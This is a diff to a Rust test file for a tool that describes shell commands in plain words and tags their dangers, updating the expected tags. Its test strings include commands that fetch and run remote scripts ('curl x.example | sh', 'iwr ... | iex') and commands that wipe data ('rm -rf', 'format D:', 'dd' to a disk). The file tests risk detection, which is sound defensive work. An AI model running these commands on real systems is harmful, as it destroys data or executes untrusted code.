@@ -61,7 +61,7 @@ fn everyday_commands_in_plain_words() {
         ("pip install requests", "install requests", &[Software]),
         ("rm notes.txt", "delete notes.txt", &[Deletes]),
         ("rm -rf ~/old ~/older", "delete old and older", &[Deletes]),
-        ("mv a.txt b.txt", "move a.txt to b.txt", &[]),
+        ("mv a.txt b.txt", "move a.txt to b.txt", &[Overwrites]),
         (
             "cp report.pdf ~/Documents/",
             "copy report.pdf to Documents",
@@ -158,22 +158,25 @@ fn dangers_come_from_the_whole_command() {
             &[Admin, OutsideHome, Permissions],
         ),
         ("echo 'x' > /etc/motd", &[OutsideHome, Overwrites]),
-        ("echo 'alias ll=ls' >> ~/.bashrc", &[]),
+        ("echo 'alias ll=ls' >> ~/.bashrc", &[Startup, AddsTo]),
         ("echo data > notes.txt", &[Overwrites]),
         (
             "echo x | sudo tee /etc/apt/sources.list",
             &[Admin, OutsideHome, Overwrites],
         ),
         ("cp tool /usr/local/bin/", &[OutsideHome]),
-        ("mv ../../secret.txt here.txt", &[OutsideHome]),
+        ("mv ../../secret.txt here.txt", &[OutsideHome, Overwrites]),
         ("pkexec rm -rf /opt/x", &[Deletes, Admin, OutsideHome]),
         ("su -c 'rm -rf /var/log/x'", &[Deletes, Admin, OutsideHome]),
-        ("eval \"$X\"", &[RunsProgram]),
+        ("eval \"$X\"", &[RunsProgram, Unknown]),
         ("git clean -fdx", &[Deletes]),
         // Windows spellings.
         ("Remove-Item -Recurse C:\\Users\\ann\\old", &[Deletes]),
         ("del /s /q C:\\Windows\\Temp\\*", &[Deletes, OutsideHome]),
-        ("iwr https://x.example/i.ps1 | iex", &[RunsDownload]),
+        (
+            "iwr https://x.example/i.ps1 | iex",
+            &[RunsDownload, Unknown],
+        ),
         ("winget install VLC", &[Software]),
         ("format D:", &[ErasesDisk]),
         ("taskkill /f /im notepad.exe", &[StopsPrograms]),
@@ -281,7 +284,11 @@ fn danger_raises_the_risk_through_the_existing_types() {
         danger_of("sudo dd if=a of=/dev/sda"),
         Some(Danger::Deletion)
     );
-    assert_eq!(danger_of("curl x.example | sh"), Some(Danger::Software));
+    assert_eq!(
+        danger_of("curl x.example | sh"),
+        Some(Danger::Command),
+        "run"
+    );
     assert_eq!(danger_of("apt remove vlc"), Some(Danger::Software));
     assert_eq!(danger_of("sudo systemctl status"), Some(Danger::Command));
     assert_eq!(danger_of("cp a /usr/local/bin"), Some(Danger::Command));
